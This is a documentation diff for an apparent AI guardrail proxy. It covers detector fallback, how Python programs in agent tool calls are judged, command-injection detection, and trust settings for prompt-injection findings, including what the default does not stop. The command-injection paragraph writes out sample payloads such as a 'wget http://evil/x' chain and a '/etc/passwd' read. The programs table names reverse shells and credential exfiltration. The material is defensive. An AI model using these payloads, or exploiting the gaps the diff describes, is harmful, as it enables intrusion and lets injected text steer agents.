@@ -327,7 +327,19 @@ plugins:
   ranges or the whole content.
 
 A gap on an id the profile enables, or any skipped content, applies the
-route's failure mode as if the detector had failed. The detections it did
+route's failure mode as if the detector had failed, **unless another detector
+checked it**. So `ml-detectors` beside `cloud-guardrails` keeps a German prompt
+answered that the cloud check does not support. It counts only when:
+
+- the other detector answered in time, skipped nothing, and lists the id as
+  checked. A finding of that id is not enough, whatever its score;
+- for skipped content, others checked every enabled id of the detector that
+  skipped it;
+- the id is not pinned to the detector that left it out, and enough detectors
+  for its `minDetectors` are left.
+
+The verdict's reasons, and so the decision record, still name the detector that
+did not check and those that did. The detections it did
 return still count, and content larger than one window is blocked. The
 verdict's reasons name the detector and the ids or byte ranges. The guard
 reads the normalized copy the same way: a failure or a skipped part there
@@ -395,8 +407,9 @@ an error that says so.
   ends it first, as an error and never as a pass. Profiles of your own keep the
   value you give them.
 - **False alarms.** The injection classifiers also flag harmless text: one
-  sentence about a shipping report repeated 130 times is blocked, and so were
-  15% of 124 ordinary messages of 4 to 20 words. See
+  sentence about a shipping report repeated 130 times is flagged, and so were
+  15% of 124 ordinary messages of 4 to 20 words. What a finding then does
+  [depends on who wrote the text](#prompt-injection-who-wrote-the-text). See
   [known gaps](known-gaps.md) and `cigua coverage` for the measured rates.
 
 `hack/chart-ml-detectors-test.sh` tests the chart. `ML=1
@@ -478,6 +491,24 @@ result, eight rules that depend on this (`lineRules` in `detector.go`: 932125,
 one line matches on its own. Every other rule still reads the text whole. What
 it costs is in the [known gaps](known-gaps.md#pipe-to-shell-in-prompts-and-tool-results).
 
+**A Python program in a tool call is judged by what it does
+([ADR-0089](adr/0089-programs-in-tool-calls-are-read.md)).** A whole file has
+every form the rule set looks for. For an argument that holds a program (`code`,
+`source`, `cell_source`, `snippet` and similar names, the names an AgentPolicy
+adds with `toolClasses[].programArguments`, the content of a `.py` file that is
+written), the guard follows the program without running it:
+
+| What the reader finds | What happens |
+|---|---|
+| harm: deletes the disk or a home directory, a reverse shell, a download or decoded text that is run, credentials read and sent, a start-up file from the network, a fork bomb, a security tool switched off | `CG-AG-006`, score 0.9 |
+| nothing: every statement was followed, and none acts on something the program itself fixes outside its directory | CRS and the shell reader get the call without this text; every other detector reads all of it |
+| anything else: a fixed address or place, a command, a name computed at run time, a syntax or size it does not read, another language | as before: CRS reads the text |
+
+A program that does nothing harmful but is badly written passes: the guard does
+not judge code quality. `script` is read as shell, a sibling `language` other
+than Python takes the argument out, and calls over 64 KiB are not read this way.
+What it misses is in the [known gaps](known-gaps.md#programs-in-tool-calls).
+
 **SQL and Python an agent writes are not an attack by their form (coraza-crs
 0.9.0).** CRS is written for form fields, where a statement or a line of code
 has no business: 942350 matches the second statement of any SQL script, 942151
@@ -488,7 +519,8 @@ that `--paranoia 2` and up add are not read this way.
 
 - *SQL.* One complete statement, or a script that creates the tables it uses,
   with none of what an injection leaves behind: a statement on another table
-  after a condition, `UNION`, a condition that starts with a constant or
+  after a condition, `UNION` (since 0.10.0 only when the script did not create
+  every table the statement names), a condition that starts with a constant or
   compares a thing with itself, a comment that cuts a line off, a value that
   touches a word, catalog tables, functions that wait, read files or take text
   apart. Its string literals and comments are matched on their own, as the
@@ -499,6 +531,18 @@ that `--paranoia 2` and up add are not read this way.
 - *Code.* `if a == b` where `cmd.exe` could not run a command after it, `> (`
   with its space, which no shell reads as a substitution, and Python's `ord`
   and `chr` outside PHP and away from constants.
+
+**A value that ends a command and adds one is an injection (coraza-crs 0.11.0,
+[ADR-0090](adr/0090-command-injection-by-form.md)).** `127.0.0.1; wget
+http://evil/x`, `x$(id)`, `"; cat${IFS}/etc/passwd; "` or `%0Aid` in an argument is
+`CG-CODE-001`, whatever program is named. A small shell reader (`shellform.go`)
+looks for a separator, a line break or a substitution and for something a shell
+runs behind it, in each quoting and under each encoding. It does not read an
+argument that is declared as a command or a program (`command`, `script`, `code`
+and names that end in them) or the text of a file (`content`, `new_string`), and it
+leaves sentences and documents alone, except in an argument that holds one name,
+such as `host` or `path`. A command alone (`id`) breaks out of nothing and is not
+reported. A prompt or a reply is read only when it is one such line.
 
 The other rules of the set apply as before. What this costs is in the
 [known gaps](known-gaps.md#sql-and-code-written-whole-are-judged-by-what-an-injection-leaves-behind).
@@ -770,6 +814,9 @@ Anthropic `permission_error`, AWS `AccessDeniedException`, Google
 `PERMISSION_DENIED`, JSON-RPC error `-32001` for MCP/A2A; see [providers](providers.md)). Failure
 mode per direction: tool calls/results closed, chat open (SecurityProfile).
 
+A finding whose action is `flag` takes no part in a redaction that another
+finding causes: its span is not masked, and it needs none.
+
 `POST /v1/scan` with `parts` (the strings of one structured value, such as a
 tool output, with `content` them joined by two newlines) inspects and
 records the joined value once. When it does not pass, each part is inspected
@@ -788,6 +835,96 @@ request's action when it was not `allow`, and a block later in the stream
 ends it with an error event (B396). The header is set on replies only. Until
 2026-12-11 ext_proc set it only on a block or a rewritten body, and a
 rewritten request carried it to the upstream (B466).
+
+## Prompt injection: who wrote the text
+
+A prompt-injection finding does not have to block ([ADR-0088](adr/0088-injection-findings-restrict.md)).
+Two settings of the SecurityProfile decide, by who wrote the text:
+
+```yaml
+spec:
+  injection:
+    userPrompts: trusted         # trusted (default) | untrusted
+    untrustedContent: restrict   # restrict (default) | block
+```
+
+**Set `userPrompts: untrusted` when strangers use the application**, such as a
+public chatbot. There the user is the adversary: jailbreaks, attempts to read the
+system prompt. The default is right only for an assistant whose users you trust,
+and the guard cannot tell which one it protects. The chart and `cigua init` write
+`trusted` into the profile with both values explained, and the chart's install
+notes warn until you choose `untrusted`. The guard warns at start when a profile
+does not say.
+
+| Text | Default | With the stricter setting |
+|---|---|---|
+| The user's own prompt | Flagged, passes | `userPrompts: untrusted`: the profile's action, for everything in the prompt, files included |
+| The model's chat reply | Flagged, passes, so that a reply that quotes such a prompt passes too | the same |
+| Tool result, fetched page, retrieved document, file, media, another agent's message, tool definition | **Restricts the session** | `untrustedContent: block`: the profile's action |
+| Text whose author the request does not name | As a tool result | as a tool result |
+| Tool definition with a known hidden order (`cigua-tool-descriptions`) | Blocks | blocks |
+| System prompt, tool-call arguments, media in a reply | The profile's action | the same |
+
+*Restricts* means: the text passes with action `flag`, and flow control holds
+every later privileged or egress call of the session for approval, or refuses it
+under `flow.mode: strict`, whatever its arguments. The hit is `flagged_session`.
+Read and write calls and the conversation go on. The mark lasts 30 minutes from
+the last flagged content. A call held this way names the finding and the content
+it was in ([why a call was held](console.md#why-a-call-was-held)).
+
+The settings cover the ids of the category `prompt_injection` (without
+`CG-PI-006`) and `CG-AG-001`, and only where the profile's `defaultAction` would
+decide. **A rule that names an action keeps it**: `{id: CG-PI-001, action: block}`
+blocks everywhere, and `action: flag` only records, without a mark. The settings
+never make a profile stricter.
+
+**When a mark would hold nothing, the finding blocks as before**, and the verdict
+says why. A session is restricted only when all of these are true:
+
+- the exchange has a [session id](#session-identity);
+- an AgentPolicy covers the agent, has `toolClasses`, does not only `monitor`,
+  and allows at least one privileged or egress tool;
+- this guard inspects replies (not `-no-response-inspection`).
+
+So a guard with only a SecurityProfile still blocks an injected tool result. The
+guard warns at start and at each reload when no loaded policy can hold a call. If
+the mark cannot be stored, the text is blocked.
+
+### Text the user did not write inside a prompt
+
+Many applications paste retrieved text into the user message, and the guard sees
+one user message. From best to weakest:
+
+1. Send the text as what it is: a `tool` message, or a `document` or
+   `search_result` block inside a tool result. Only that part is untrusted.
+2. With the Scan API or an SDK, scan it by itself with `provenance: untrusted`, or
+   mark a formatted prompt `provenance: unknown`. The LangChain, LlamaIndex and
+   Semantic Kernel hooks of the Python SDK do so for the prompts they get
+   already formatted.
+3. Through a gateway, send `X-Cigua-Prompt-Origin: unknown` (or `untrusted`) with
+   the request, or `prompt_origin` in `/v1/scan/message`. It covers every user
+   message of the request.
+
+These only lower trust, so any client may send them, and a value the guard does
+not know counts as `unknown`. Plain text, a form or a JSON API the guard does not
+know is of unknown origin by itself, outside a `user` role.
+
+### What the default does not stop
+
+A restricted text still reaches the model. It can make the model lie to the user
+or recommend a bad link, and no tool call shows it. Exfiltration links, malicious
+packages and a leaked system prompt in the reply keep their own checks. Where a
+person acts on the answer alone, set `untrustedContent: block`. A tool classed
+`read` is never held: class one that fetches any URL `egress`. More in
+[known gaps](known-gaps.md#an-injection-finding-does-not-stop-harm-without-a-tool-call).
+
+### The behaviour before this change
+
+```yaml
+injection: {userPrompts: untrusted, untrustedContent: block}
+```
+
+The `strict` profile of `cigua init` sets both.
 
 ## Limits and metrics
 
@@ -1438,6 +1575,8 @@ first of these that applies:
   (flow `strict`) as `unknown_session`. The session becomes known through
   its own traffic, for example the user's prompt scanned in it. A parent
   session does not make it known.
+- Without a session id, a prompt-injection finding in untrusted content blocks
+  instead of [restricting the session](#prompt-injection-who-wrote-the-text).
 - A2A contexts and tasks belong to the identity that first used them, from
   any of its sessions. AgentPolicy `spec.a2aBinding: session` binds them
   to that identity's session: another session is blocked as `CG-AG-005`,
@@ -1473,7 +1612,7 @@ such as U+00A0, is part of the key (B483):
 ```sh
 kubectl -n cigua-system create secret generic cigua-session-keys \
   --from-literal=hook-2026="$(openssl rand -base64 48)"
-helm upgrade cigua deploy/helm/cigua --set guard.sessionKeysSecret=cigua-session-keys
+helm upgrade cigua deploy/helm/cigua --reuse-values --set guard.sessionKeysSecret=cigua-session-keys
 ```
 
 Give the hook the same value as `CIGUA_SESSION_KEY` and the id as
